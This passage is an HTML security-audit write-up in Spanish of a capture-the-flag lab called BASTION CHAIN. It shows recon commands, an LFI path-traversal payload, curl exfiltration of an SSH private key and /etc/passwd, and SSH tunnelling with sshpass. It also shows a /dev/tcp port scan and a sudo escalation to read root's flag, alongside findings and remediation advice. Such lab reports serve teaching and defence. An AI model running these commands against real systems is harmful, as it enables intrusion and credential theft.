@@ -1,0 +1,931 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>BASTION CHAIN — Auditoría de Seguridad Black-Box</title>
+<style>
+@page {
+  size: A4;
+  margin: 20mm 15mm 18mm 15mm;
+  @top-left {
+    content: "BASTION CHAIN — Auditoría de Seguridad Black-Box";
+    font-family: "DejaVu Sans", sans-serif;
+    font-size: 7.5pt;
+    color: #64748b;
+  }
+  @top-right {
+    content: "Whoami-Labs · 2026-12-20";
+    font-family: "DejaVu Sans", sans-serif;
+    font-size: 7.5pt;
+    color: #64748b;
+  }
+  @bottom-center {
+    content: "Página " counter(page) " de " counter(pages);
+    font-family: "DejaVu Sans", sans-serif;
+    font-size: 7.5pt;
+    color: #64748b;
+  }
+}
+@page :first {
+  @top-left { content: ""; }
+  @top-right { content: ""; }
+}
+html { font-family: "DejaVu Sans", sans-serif; }
+body {
+  font-size: 9.6pt;
+  line-height: 1.45;
+  color: #1f2937;
+  margin: 0;
+}
+h1 {
+  font-size: 21pt;
+  color: #0f2a4a;
+  margin: 0 0 4mm 0;
+  padding-bottom: 3mm;
+  border-bottom: 3px solid #2563eb;
+  line-height: 1.15;
+}
+h1::before {
+  content: "INFORME DE AUDITORÍA DE SEGURIDAD";
+  display: block;
+  font-size: 8.5pt;
+  letter-spacing: 1.4px;
+  color: #2563eb;
+  margin-bottom: 2mm;
+  font-weight: bold;
+}
+h2 {
+  font-size: 14pt;
+  color: #0f2a4a;
+  margin-top: 7mm;
+  margin-bottom: 2mm;
+  padding-bottom: 1mm;
+  border-bottom: 1px solid #cbd5e1;
+  break-after: avoid;
+}
+h3 {
+  font-size: 11.3pt;
+  color: #1e40af;
+  margin-top: 5mm;
+  margin-bottom: 1.5mm;
+  break-after: avoid;
+}
+p { margin: 0 0 2.4mm 0; text-align: justify; }
+ul, ol { margin: 0 0 2.4mm 0; padding-left: 6mm; }
+li { margin-bottom: 0.8mm; }
+a { color: #1e40af; text-decoration: none; }
+hr { border: none; border-top: 1px solid #cbd5e1; margin: 4mm 0; }
+strong { color: #0f172a; }
+blockquote {
+  border-left: 3px solid #2563eb;
+  background: #f8fafc;
+  margin: 2mm 0 3mm 0;
+  padding: 2mm 3mm;
+  color: #334155;
+  font-size: 8.8pt;
+}
+code {
+  font-family: "DejaVu Sans Mono", monospace;
+  font-size: 8.3pt;
+  background: #f1f5f9;
+  color: #b91c1c;
+  padding: 0.3mm 1mm;
+  border-radius: 2px;
+}
+pre {
+  background: #f8fafc;
+  border: 1px solid #e2e8f0;
+  border-left: 3px solid #2563eb;
+  border-radius: 2px;
+  padding: 2.5mm 3.5mm;
+  margin: 2mm 0 3.5mm 0;
+  font-size: 7.5pt;
+  line-height: 1.38;
+  color: #0f172a;
+  white-space: pre-wrap;
+  overflow-wrap: break-word;
+  break-inside: avoid;
+}
+pre code {
+  background: transparent;
+  color: inherit;
+  padding: 0;
+  font-size: inherit;
+  border-radius: 0;
+}
+table {
+  width: 100%;
+  border-collapse: collapse;
+  margin: 2mm 0 4mm 0;
+  font-size: 8.1pt;
+  break-inside: avoid;
+}
+th {
+  background: #1e3a8a;
+  color: #ffffff;
+  text-align: left;
+  padding: 1.5mm 2mm;
+  border: 1px solid #1e3a8a;
+  font-weight: bold;
+}
+td {
+  border: 1px solid #cbd5e1;
+  padding: 1.2mm 2mm;
+  vertical-align: top;
+}
+tr:nth-child(even) td { background: #f8fafc; }
+img {
+  display: block;
+  max-width: 100%;
+  height: auto;
+  margin: 3mm auto 1.5mm auto;
+  border: 1px solid #cbd5e1;
+  border-radius: 2px;
+  break-inside: avoid;
+}
+p > em:only-child {
+  display: block;
+  text-align: center;
+  color: #475569;
+  font-size: 8.3pt;
+  margin-top: 0;
+}
+.toc {
+  background: #f8fafc;
+  border: 1px solid #cbd5e1;
+  border-radius: 3px;
+  padding: 3mm 5mm;
+  margin: 4mm 0 6mm 0;
+  break-inside: avoid;
+}
+.toc .toctitle {
+  display: block;
+  font-size: 11.5pt;
+  font-weight: bold;
+  color: #0f2a4a;
+  margin-bottom: 2mm;
+}
+.toc ul { list-style: none; padding-left: 0; margin: 0; }
+.toc li { margin: 0.9mm 0; font-size: 9.2pt; }
+.toc a { color: #1e40af; text-decoration: none; }
+</style>
+</head>
+<body>
+<h1 id="bastion-chain-auditoria-de-seguridad-black-box">BASTION CHAIN — Auditoría de Seguridad Black-Box</h1>
+<p><strong>Plataforma:</strong> Whoami-Labs<br />
+<strong>Categoría:</strong> Pivoting &amp; Lateral Movement<br />
+<strong>Dificultad:</strong> Insane (8/8)<br />
+<strong>Fecha de ejecución:</strong> 20 de diciembre de 2026<br />
+<strong>Autor:</strong> chifay<br />
+<strong>Objetivo inicial:</strong> <code>10.10.2.10</code><br />
+<strong>Alcance observado:</strong> <code>10.10.2.0/24</code> (segmento corp) y <code>10.10.3.0/24</code> (segmento interno seguro)<br />
+<strong>Enfoque:</strong> 100 % black-box — sin acceso a código fuente, Dockerfiles ni imágenes del laboratorio; solo enumeración y explotación remotas.<br />
+<strong>Resultado:</strong> Compromiso total de la cadena de tres servidores y captura de la flag final.</p>
+<p><img alt="Validación de la flag en la plataforma" src="evidencias/validacion_flag.png" /></p>
+<p><em>Captura de validación de la flag en la plataforma Whoami-Labs.</em></p>
+<hr />
+<div class="toc"><span class="toctitle">Contenido</span><ul>
+<li><a href="#1-resumen-ejecutivo">1. Resumen ejecutivo</a></li>
+<li><a href="#2-alcance-entorno-y-metodologia">2. Alcance, entorno y metodología</a></li>
+<li><a href="#3-topologia-observada">3. Topología observada</a></li>
+<li><a href="#4-cadena-de-ataque">4. Cadena de ataque</a></li>
+<li><a href="#5-fases-detalladas">5. Fases detalladas</a></li>
+<li><a href="#6-hallazgos-de-seguridad">6. Hallazgos de seguridad</a></li>
+<li><a href="#7-mapeo-mitre-attck">7. Mapeo MITRE ATT&amp;CK</a></li>
+<li><a href="#8-remediacion-priorizada">8. Remediación priorizada</a></li>
+<li><a href="#9-mapeo-nist-csf-20-resumen">9. Mapeo NIST CSF 2.0 (resumen)</a></li>
+<li><a href="#10-conclusion">10. Conclusión</a></li>
+<li><a href="#anexo-a-comandos-utilizados">Anexo A — Comandos utilizados</a></li>
+<li><a href="#anexo-b-credenciales-comprometidas-entorno-de-laboratorio">Anexo B — Credenciales comprometidas (entorno de laboratorio)</a></li>
+<li><a href="#anexo-c-evidencias-y-archivos">Anexo C — Evidencias y archivos</a></li>
+<li><a href="#anexo-d-flag">Anexo D — Flag</a></li>
+</ul>
+</div>
+
+<h2 id="1-resumen-ejecutivo">1. Resumen ejecutivo</h2>
+<p>BASTION CHAIN simula una cadena de tres servidores repartidos en dos segmentos: un visor de documentos web (<code>www</code>), un bastión de salto (<code>bastion</code>) y un servidor seguro (<code>secure</code>) en la red interna. El único activo expuesto inicialmente en <code>10.10.2.10</code> es un servidor Apache con una aplicación PHP de visor de documentos ("Corp Docs") y SSH.</p>
+<p>La aplicación web expone el parámetro <code>?page=</code> sin validación, lo que permite lectura arbitraria de archivos (LFI / path traversal). A través de esta vulnerabilidad se leyó <code>/home/webops/.ssh/id_rsa</code>, una clave privada SSH con permisos <code>0644</code> legible por el usuario del servidor web (<code>www-data</code>). Con esa clave se obtuvo acceso SSH como <code>webops</code> en <code>www</code>, donde el archivo oculto <code>~/.inventory</code> contenía credenciales en texto plano para <code>jump@bastion</code> (<code>10.10.2.20</code>).</p>
+<p>El bastión es dual-homed (<code>10.10.2.20</code> / <code>10.10.3.20</code>) y su archivo <code>~/.next</code> contenía credenciales en texto plano para <code>auditor@secure</code> (<code>10.10.3.30</code>), el único host adicional descubierto en el segmento interno <code>10.10.3.0/24</code>. Mediante túneles SSH locales a través de <code>www</code> y del bastión se alcanzó <code>secure</code>, donde el usuario <code>auditor</code> disponía de <code>(ALL) NOPASSWD: ALL</code> en sudoers. Esto permitió escalar a <code>root</code> y leer <code>/root/flag.txt</code>.</p>
+<p><strong>Flag final:</strong> <code>PivotLabs{...}</code></p>
+<h3 id="nivel-de-riesgo">Nivel de riesgo</h3>
+<table>
+<thead>
+<tr>
+<th>Indicador</th>
+<th>Valoración</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Riesgo global de la cadena</td>
+<td><strong>Crítico</strong></td>
+</tr>
+<tr>
+<td>Autenticación requerida para el primer acceso</td>
+<td>Ninguna</td>
+</tr>
+<tr>
+<td>Complejidad de explotación</td>
+<td>Baja</td>
+</tr>
+<tr>
+<td>Impacto</td>
+<td>Compromiso total de <code>www</code>, <code>bastion</code> y <code>secure</code>; acceso a root y a la flag</td>
+</tr>
+<tr>
+<td>Vector principal</td>
+<td>LFI no autenticada → exfiltración de clave SSH → credenciales en texto plano → túnel SSH → sudo sin contraseña</td>
+</tr>
+</tbody>
+</table>
+<h3 id="recomendaciones-clave">Recomendaciones clave</h3>
+<ol>
+<li>Corregir la LFI con una lista blanca de documentos y validación canónica de rutas.</li>
+<li>Rotar de inmediato la clave de <code>webops</code> y las contraseñas de <code>jump</code> y <code>auditor</code>; eliminar claves y credenciales expuestas.</li>
+<li>Eliminar secretos en texto plano del disco (<code>.inventory</code>, <code>.next</code>) y usar un gestor de secretos o certificados SSH de corta duración.</li>
+<li>Retirar <code>(ALL) NOPASSWD: ALL</code> de <code>auditor</code> y aplicar mínimo privilegio en <code>sudo</code>.</li>
+<li>Restringir el reenvío SSH en el bastión (<code>AllowTcpForwarding</code>, <code>PermitOpen</code>), añadir MFA, ACLs por IP de origen y monitorización de túneles.</li>
+</ol>
+<hr />
+<h2 id="2-alcance-entorno-y-metodologia">2. Alcance, entorno y metodología</h2>
+<h3 id="21-enfoque-black-box">2.1 Enfoque black-box</h3>
+<p>La auditoría se realizó exclusivamente desde la red, sin consultar el código fuente ni la configuración de los contenedores antes de la explotación. El código de <code>index.php</code> se obtuvo a través de la propia vulnerabilidad LFI, lo que constituye divulgación de código fuente desde la perspectiva del atacante y no acceso previo al mismo.</p>
+<h3 id="22-actividades-realizadas">2.2 Actividades realizadas</h3>
+<ul>
+<li>Descubrimiento de puertos y detección de servicios/versiones con Nmap.</li>
+<li>Descubrimiento de contenido web con <code>ffuf</code> y análisis manual de la aplicación.</li>
+<li>Pruebas de path traversal/LFI sobre el parámetro <code>?page=</code>.</li>
+<li>Exfiltración de archivos sensibles y de la clave privada SSH de <code>webops</code>.</li>
+<li>Acceso SSH y enumeración local de <code>www</code> (usuario, red, archivos, credenciales, SUID, servicios).</li>
+<li>Pivoting mediante reenvío de puertos SSH local (<code>ssh -L</code>) a través de <code>www</code> hacia el bastión.</li>
+<li>Enumeración del bastión, descubrimiento del segmento interno <code>10.10.3.0/24</code> y escaneo de puertos de <code>secure</code>.</li>
+<li>Segundo pivote SSH a través del bastión hacia <code>secure</code>.</li>
+<li>Enumeración de <code>sudo</code>, escalada a root y lectura de la flag.</li>
+</ul>
+<h3 id="23-herramientas">2.3 Herramientas</h3>
+<p><code>nmap 7.993</code>, <code>curl</code>, <code>ffuf</code>, <code>ssh</code>, <code>sshpass</code>, <code>ssh-keygen</code>, <code>python3</code>, <code>ping</code>, <code>bash</code> (<code>/dev/tcp</code>), <code>qterminal</code> (captura de evidencia visual).</p>
+<h3 id="24-nota-sobre-el-origen-de-la-auditoria">2.4 Nota sobre el origen de la auditoría</h3>
+<p>El host de auditoría (Kali) tiene la dirección <code>10.10.2.1</code> en el segmento <code>10.10.2.0/24</code>. El acceso al segmento interno <code>10.10.3.0/24</code> se realizó exclusivamente a través del bastión mediante túneles SSH, siguiendo la cadena prevista del laboratorio.</p>
+<hr />
+<h2 id="3-topologia-observada">3. Topología observada</h2>
+<table>
+<thead>
+<tr>
+<th>Host</th>
+<th>Interfaces / IP</th>
+<th>Rol</th>
+<th>Servicios expuestos</th>
+<th>Usuario comprometido</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Kali (auditor)</td>
+<td><code>10.10.2.1/24</code></td>
+<td>Origen de auditoría</td>
+<td>—</td>
+<td><code>chifay</code></td>
+</tr>
+<tr>
+<td><code>www</code></td>
+<td><code>10.10.2.10/24</code> (corp), <code>10.10.1.10/24</code> (DMZ)</td>
+<td>Visor de documentos web</td>
+<td><code>22/tcp</code> OpenSSH 8.9p1 Ubuntu 3ubuntu0.17, <code>80/tcp</code> Apache httpd 2.4.52 (Ubuntu)</td>
+<td><code>webops</code></td>
+</tr>
+<tr>
+<td><code>bastion</code></td>
+<td><code>10.10.2.20/24</code> (corp), <code>10.10.3.20/24</code> (secure)</td>
+<td>Bastión de salto</td>
+<td><code>22/tcp</code> OpenSSH 8.9p1 Ubuntu 3ubuntu0.17</td>
+<td><code>jump</code></td>
+</tr>
+<tr>
+<td><code>secure</code></td>
+<td><code>10.10.3.30/24</code> (secure)</td>
+<td>Servidor seguro / flag</td>
+<td><code>22/tcp</code> OpenSSH 8.9p1 Ubuntu 3ubuntu0.17</td>
+<td><code>auditor</code> → <code>root</code></td>
+</tr>
+</tbody>
+</table>
+<pre><code>Segmento Corp 10.10.2.0/24                          Segmento Secure 10.10.3.0/24
+┌────────────────────────────────────────────┐       ┌──────────────────────────────┐
+│  Kali (10.10.2.1)                          │       │                              │
+│      │ HTTP/80 (LFI)                       │       │   secure (10.10.3.30)        │
+│      ▼                                     │       │   SSH/22 · /root/flag.txt    │
+│  www (10.10.2.10) ──SSH/22──► bastion      │       │        ▲                     │
+│  eth0 DMZ: 10.10.1.10        10.10.2.20    │       │        │ SSH/22 vía túnel    │
+│                              eth1: 10.10.3.20 ──────┼────────┘                     │
+└────────────────────────────────────────────┘       └──────────────────────────────┘
+</code></pre>
+<p><strong>Ruta de compromiso:</strong> <code>Kali (10.10.2.1)</code> → <code>www (10.10.2.10)</code> → <code>bastion (10.10.2.20 / 10.10.3.20)</code> → <code>secure (10.10.3.30)</code>.</p>
+<hr />
+<h2 id="4-cadena-de-ataque">4. Cadena de ataque</h2>
+<table>
+<thead>
+<tr>
+<th>Fase</th>
+<th>Acción</th>
+<th>Resultado</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1. Reconocimiento</td>
+<td>Nmap y análisis HTTP sobre <code>10.10.2.10</code></td>
+<td><code>22/tcp</code> SSH y <code>80/tcp</code> Apache; app "Corp Docs" con <code>?page=</code></td>
+</tr>
+<tr>
+<td>2. Explotación web</td>
+<td>Path traversal en <code>?page=</code></td>
+<td>Lectura de <code>/etc/passwd</code> y del código de <code>index.php</code></td>
+</tr>
+<tr>
+<td>3. Exfiltración</td>
+<td>Lectura de <code>/home/webops/.ssh/id_rsa</code></td>
+<td>Clave privada SSH de <code>webops</code> (archivo <code>0644</code>)</td>
+</tr>
+<tr>
+<td>4. Foothold</td>
+<td>SSH como <code>webops</code> a <code>10.10.2.10</code></td>
+<td>Acceso a <code>www</code>; lectura de <code>~/.inventory</code></td>
+</tr>
+<tr>
+<td>5. Pivote 1</td>
+<td>Túnel SSH local a través de <code>www</code> hacia <code>10.10.2.20:22</code></td>
+<td>Acceso a <code>bastion</code> como <code>jump</code>; lectura de <code>~/.next</code></td>
+</tr>
+<tr>
+<td>6. Descubrimiento</td>
+<td>Ping sweep y escaneo de puertos desde <code>bastion</code></td>
+<td>Hosts <code>10.10.3.1</code>, <code>.20</code>, <code>.30</code>; <code>secure</code> solo expone <code>22/tcp</code></td>
+</tr>
+<tr>
+<td>7. Pivote 2</td>
+<td>Túnel SSH local a través de <code>bastion</code> hacia <code>10.10.3.30:22</code></td>
+<td>Acceso a <code>secure</code> como <code>auditor</code></td>
+</tr>
+<tr>
+<td>8. Privilege escalation</td>
+<td><code>sudo -l</code> y <code>sudo cat /root/flag.txt</code></td>
+<td><code>uid=0(root)</code> y flag final</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="5-fases-detalladas">5. Fases detalladas</h2>
+<h3 id="51-reconocimiento-de-1010210">5.1 Reconocimiento de <code>10.10.2.10</code></h3>
+<p>Se realizó un escaneo completo de puertos TCP y detección de servicios:</p>
+<pre><code class="language-bash">nmap -Pn -sT -p- --min-rate 2000 -T4 10.10.2.10 -oN nmap_all.txt
+nmap -Pn -sT -sV -sC -p22,80 10.10.2.10 -oN nmap_sv.txt
+</code></pre>
+<p>Resultado relevante:</p>
+<pre><code>PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.17 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Apache httpd 2.4.52 ((Ubuntu))
+|_http-title: Corp Docs
+</code></pre>
+<p>La aplicación web se presentaba como <strong>Corporate Document Viewer</strong> y enlazaba a <code>?page=welcome.txt</code> y <code>?page=status.txt</code>:</p>
+<pre><code class="language-bash">curl -s http://10.10.2.10/ | grep -E '&lt;title&gt;|page='
+</code></pre>
+<pre><code class="language-html">&lt;head&gt;&lt;title&gt;Corp Docs&lt;/title&gt;&lt;/head&gt;
+&lt;p&gt;Use ?page= to open internal documents.&lt;/p&gt;
+&lt;li&gt;&lt;a href=&quot;?page=welcome.txt&quot;&gt;welcome.txt&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href=&quot;?page=status.txt&quot;&gt;status.txt&lt;/a&gt;&lt;/li&gt;
+</code></pre>
+<p>El descubrimiento de contenido con <code>ffuf</code> contra el diccionario <code>common.txt</code> de <code>dirb</code> confirmó <code>index.php</code> (200) y recursos protegidos (403):</p>
+<pre><code class="language-bash">ffuf -u http://10.10.2.10/FUZZ -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403 -t 50
+</code></pre>
+<pre><code>.htaccess               [Status: 403, Size: 275]
+.hta                    [Status: 403, Size: 275]
+index.php               [Status: 200, Size: 279]
+.htpasswd               [Status: 403, Size: 275]
+server-status           [Status: 403, Size: 275]
+</code></pre>
+<p><strong>Evidencia visual:</strong> <a href="evidencias/evidencia_1_recon_lfi.png"><code>evidencias/evidencia_1_recon_lfi.png</code></a></p>
+<p><img alt="Evidencia 1 — Reconocimiento y LFI" src="evidencias/evidencia_1_recon_lfi.png" /></p>
+<p><em>Evidencia 1. Reconocimiento de <code>10.10.2.10</code>, confirmación de la aplicación Corp Docs, lectura de <code>/etc/passwd</code> mediante <code>?page=</code> y exfiltración de la clave privada de <code>webops</code>.</em></p>
+<hr />
+<h3 id="52-lfi-path-traversal-en-page">5.2 LFI / Path Traversal en <code>?page=</code></h3>
+<p>El parámetro <code>page</code> se pasaba directamente a funciones de archivo de PHP. La prueba con una ruta absoluta devolvió el contenido de <code>/etc/passwd</code>:</p>
+<pre><code class="language-bash">curl -s &quot;http://10.10.2.10/?page=../../../../etc/passwd&quot; | tail -3
+</code></pre>
+<pre><code>systemd-timesync:x:104:105:systemd Time Synchronization,,,:/run/systemd:/usr/sbin/nologin
+sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
+webops:x:1000:1000::/home/webops:/bin/bash
+</code></pre>
+<p>La lectura de <code>/var/www/html/index.php</code> a través de la propia LFI reveló el código vulnerable:</p>
+<pre><code class="language-php">&lt;?php
+if (isset($_GET['page'])) {
+    $file = $_GET['page'];
+    if (file_exists($file)) {
+        readfile($file);
+        exit;
+    }
+}
+?&gt;
+</code></pre>
+<p>No existe lista blanca, normalización de ruta (<code>realpath</code>) ni comprobación de que el archivo permanezca dentro del directorio de documentos. <code>readfile()</code> se ejecuta con el usuario del servidor web (<code>www-data</code>), por lo que la lectura está limitada a archivos legibles por ese usuario. Se comprobó que <code>/etc/shadow</code> devolvía una respuesta 200 con 0 bytes (sin contenido), confirmando que el proceso no tenía privilegios de root.</p>
+<p>La clave privada de <code>webops</code> sí era legible por <code>www-data</code> debido a una asignación de permisos incorrecta:</p>
+<pre><code>-rw-r--r-- 1 webops webops 1811 /home/webops/.ssh/id_rsa
+drwxr-xr-x 2 webops webops      /home/webops/.ssh
+</code></pre>
+<p>La exfiltración se realizó con:</p>
+<pre><code class="language-bash">curl -s &quot;http://10.10.2.10/?page=/home/webops/.ssh/id_rsa&quot; -o loot/webops_id_rsa
+chmod 600 loot/webops_id_rsa
+ssh-keygen -y -f loot/webops_id_rsa &gt;/dev/null &amp;&amp; echo &quot;clave SSH valida&quot;
+</code></pre>
+<p>La clave se validó correctamente (<code>clave SSH valida</code>) y permitió autenticarse como <code>webops</code> en <code>10.10.2.10</code>.</p>
+<hr />
+<h3 id="53-foothold-en-www-y-busqueda-de-credenciales">5.3 Foothold en <code>www</code> y búsqueda de credenciales</h3>
+<pre><code class="language-bash">ssh -i loot/webops_id_rsa webops@10.10.2.10 'id; hostname; ip -brief addr; ls -la'
+</code></pre>
+<p>Resultado:</p>
+<pre><code>uid=1000(webops) gid=1000(webops) groups=1000(webops)
+www
+lo               UNKNOWN        127.0.0.1/8 ::1/128
+eth0@if21        UP             10.10.1.10/24
+eth1@if22        UP             10.10.2.10/24
+</code></pre>
+<p>En el directorio home de <code>webops</code> destacaba el archivo oculto <code>.inventory</code> (permisos <code>0600</code>, propietario <code>webops</code>), legible tras el acceso SSH:</p>
+<pre><code class="language-bash">cat ~/.inventory
+</code></pre>
+<pre><code>bastion=bastion
+user=jump
+pass=[REDACTED]
+</code></pre>
+<p>Se enumeraron también servicios en escucha (<code>22/tcp</code> y <code>80/tcp</code>), binarios SUID estándar y la ausencia de <code>sudo</code> en <code>www</code>; no se identificó una ruta local de escalada en este host. El camino era el movimiento lateral hacia el bastión.</p>
+<p><strong>Evidencia visual:</strong> <a href="evidencias/evidencia_2_www_bastion.png"><code>evidencias/evidencia_2_www_bastion.png</code></a></p>
+<p><img alt="Evidencia 2 — Acceso a www y salto al bastión" src="evidencias/evidencia_2_www_bastion.png" /></p>
+<p><em>Evidencia 2. Acceso SSH como <code>webops</code>, lectura de <code>~/.inventory</code>, creación del túnel local hacia el bastión, enumeración de interfaces y lectura de <code>~/.next</code>.</em></p>
+<hr />
+<h3 id="54-pivote-1-de-www-a-bastion">5.4 Pivote 1: de <code>www</code> a <code>bastion</code></h3>
+<p>Como <code>www</code> tenía conectividad con <code>10.10.2.0/24</code>, se creó un reenvío de puertos SSH local para alcanzar el SSH del bastión (<code>10.10.2.20:22</code>) a través de <code>www</code>:</p>
+<pre><code class="language-bash">ssh -i loot/webops_id_rsa -f -N -L 127.0.0.1:2222:10.10.2.20:22 webops@10.10.2.10
+</code></pre>
+<p>A continuación se accedió al bastión con las credenciales de <code>.inventory</code>:</p>
+<pre><code class="language-bash">sshpass -p '[REDACTED]' ssh -p 2222 jump@127.0.0.1 \
+  'hostname; ip -brief addr; cat ~/.next'
+</code></pre>
+<p>Resultado:</p>
+<pre><code>bastion
+lo               UNKNOWN        127.0.0.1/8 ::1/128
+eth0@if19        UP             10.10.2.20/24
+eth1@if20        UP             10.10.3.20/24
+secure=secure
+user=auditor
+pass=[REDACTED]
+</code></pre>
+<p>El bastión es dual-homed y actúa como puente entre el segmento corp (<code>10.10.2.0/24</code>) y el segmento interno (<code>10.10.3.0/24</code>). El archivo <code>~/.next</code> contenía las credenciales en texto plano de <code>auditor</code> para el host <code>secure</code>.</p>
+<hr />
+<h3 id="55-descubrimiento-del-segmento-interno-10103024">5.5 Descubrimiento del segmento interno <code>10.10.3.0/24</code></h3>
+<p>Desde el bastión se consultó <code>/etc/hosts</code> y se realizó un barrido de ping y un escaneo de puertos:</p>
+<pre><code class="language-bash">cat /etc/hosts | grep 10.10.3
+</code></pre>
+<pre><code>10.10.3.30 secure
+10.10.3.20 bastion
+</code></pre>
+<pre><code class="language-bash">for i in $(seq 1 254); do
+  (ping -c1 -W1 10.10.3.$i &gt;/dev/null 2&gt;&amp;1 &amp;&amp; echo &quot;UP 10.10.3.$i&quot;) &amp;
+done; wait
+</code></pre>
+<pre><code>UP 10.10.3.1
+UP 10.10.3.20
+UP 10.10.3.30
+</code></pre>
+<p>El escaneo de puertos de <code>10.10.3.30</code> desde el bastión mostró únicamente el puerto 22 abierto:</p>
+<pre><code class="language-bash">for p in $(seq 1 1024); do
+  (echo &gt;/dev/tcp/10.10.3.30/$p) 2&gt;/dev/null &amp;&amp; echo &quot;open $p&quot;
+done
+</code></pre>
+<pre><code>open 22
+</code></pre>
+<p>Se verificó además, mediante un escaneo completo de los 65535 puertos TCP con Python desde el bastión, que <code>10.10.3.30</code> solo exponía <code>22/tcp</code>. Del mismo modo, un escaneo completo de <code>10.10.2.20</code> desde <code>www</code> confirmó que el bastión solo exponía <code>22/tcp</code>.</p>
+<p><strong>Evidencia visual:</strong> <a href="evidencias/evidencia_3_red_interna_secure.png"><code>evidencias/evidencia_3_red_interna_secure.png</code></a></p>
+<p><img alt="Evidencia 3 — Descubrimiento de red interna y acceso a secure" src="evidencias/evidencia_3_red_interna_secure.png" /></p>
+<p><em>Evidencia 3. Descubrimiento de <code>10.10.3.0/24</code> desde el bastión, confirmación de <code>secure</code> (<code>10.10.3.30</code>) y del puerto <code>22/tcp</code>, creación del túnel hacia <code>secure</code> y acceso como <code>auditor</code>.</em></p>
+<hr />
+<h3 id="56-pivote-2-de-bastion-a-secure">5.6 Pivote 2: de <code>bastion</code> a <code>secure</code></h3>
+<p>Se creó un segundo túnel local a través del bastión para alcanzar <code>10.10.3.30:22</code>:</p>
+<pre><code class="language-bash">nohup sshpass -p '[REDACTED]' ssh -p 2222 \
+  -N -L 127.0.0.1:2223:10.10.3.30:22 jump@127.0.0.1 &gt;/dev/null 2&gt;&amp;1 &amp;
+</code></pre>
+<p>Y se accedió a <code>secure</code> con las credenciales de <code>.next</code>:</p>
+<pre><code class="language-bash">sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 'id; hostname'
+</code></pre>
+<pre><code>uid=1000(auditor) gid=1000(auditor) groups=1000(auditor)
+secure
+</code></pre>
+<hr />
+<h3 id="57-escalada-de-privilegios-y-captura-de-la-flag">5.7 Escalada de privilegios y captura de la flag</h3>
+<p>La enumeración de <code>sudo</code> como <code>auditor</code> mostró una configuración excesivamente permisiva:</p>
+<pre><code class="language-bash">sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 'sudo -l'
+</code></pre>
+<pre><code>Matching Defaults entries for auditor on secure:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin, use_pty
+
+User auditor may run the following commands on secure:
+    (ALL) NOPASSWD: ALL
+</code></pre>
+<p>La escalada a root y la lectura de la flag fueron inmediatas:</p>
+<pre><code class="language-bash">sshpass -p '[REDACTED]' ssh -p 2223 auditor@127.0.0.1 \
+  'id; sudo id; sudo ls -l /root/flag.txt; sudo cat /root/flag.txt'
+</code></pre>
+<pre><code>uid=1000(auditor) gid=1000(auditor) groups=1000(auditor)
+uid=0(root) gid=0(root) groups=0(root)
+-r-------- 1 root root 34 Dec 20 16:44 /root/flag.txt
+PivotLabs{...}
+</code></pre>
+<p><strong>Evidencia visual:</strong> <a href="evidencias/evidencia_4_privesc_flag.png"><code>evidencias/evidencia_4_privesc_flag.png</code></a></p>
+<p><img alt="Evidencia 4 — Escalada de privilegios y flag final" src="evidencias/evidencia_4_privesc_flag.png" /></p>
+<p><em>Evidencia 4. <code>sudo -l</code> con <code>(ALL) NOPASSWD: ALL</code>, confirmación de <code>uid=0(root)</code> y lectura de <code>/root/flag.txt</code>.</em></p>
+<hr />
+<h2 id="6-hallazgos-de-seguridad">6. Hallazgos de seguridad</h2>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Hallazgo</th>
+<th>Severidad</th>
+<th>CWE</th>
+<th>Activo</th>
+<th>Evidencia</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>F-01</td>
+<td>Lectura arbitraria de archivos (LFI / path traversal) en <code>index.php?page=</code></td>
+<td><strong>Crítica</strong> (cadena) / 7.5 Alta (LFI base)</td>
+<td>CWE-22, CWE-73, CWE-552</td>
+<td><code>www</code> (<code>10.10.2.10</code>)</td>
+<td>Evidencia 1</td>
+</tr>
+<tr>
+<td>F-02</td>
+<td>Clave privada SSH de <code>webops</code> legible por <code>www-data</code> (<code>id_rsa</code> 0644, <code>.ssh</code> 0755)</td>
+<td><strong>Crítica</strong></td>
+<td>CWE-522, CWE-732</td>
+<td><code>www</code></td>
+<td>Evidencia 1</td>
+</tr>
+<tr>
+<td>F-03</td>
+<td>Credenciales en texto plano en <code>~/.inventory</code> y <code>~/.next</code></td>
+<td><strong>Alta</strong></td>
+<td>CWE-312, CWE-522</td>
+<td><code>www</code>, <code>bastion</code></td>
+<td>Evidencias 2 y 3</td>
+</tr>
+<tr>
+<td>F-04</td>
+<td><code>sudo</code> sin contraseña con privilegios totales: <code>(ALL) NOPASSWD: ALL</code></td>
+<td><strong>Crítica</strong></td>
+<td>CWE-250, CWE-269</td>
+<td><code>secure</code></td>
+<td>Evidencia 4</td>
+</tr>
+<tr>
+<td>F-05</td>
+<td>Reenvío SSH y movimiento lateral sin restricciones a través del bastión</td>
+<td><strong>Alta</strong> (arquitectura)</td>
+<td>CWE-284, CWE-923</td>
+<td><code>bastion</code> / segmentación</td>
+<td>Evidencias 2 y 3</td>
+</tr>
+<tr>
+<td>F-06</td>
+<td>Divulgación de versiones, HTTP sin TLS y ausencia de cabeceras de seguridad</td>
+<td><strong>Baja</strong></td>
+<td>CWE-200, CWE-319, CWE-693</td>
+<td><code>www</code></td>
+<td>Reconocimiento</td>
+</tr>
+</tbody>
+</table>
+<h3 id="f-01-lfi-lectura-arbitraria-de-archivos-en-indexphppage">F-01 — LFI / lectura arbitraria de archivos en <code>index.php?page=</code></h3>
+<ul>
+<li><strong>Descripción:</strong> el parámetro <code>page</code> se pasa sin validación a <code>file_exists()</code> y <code>readfile()</code>, aceptando rutas absolutas y secuencias <code>../</code>.</li>
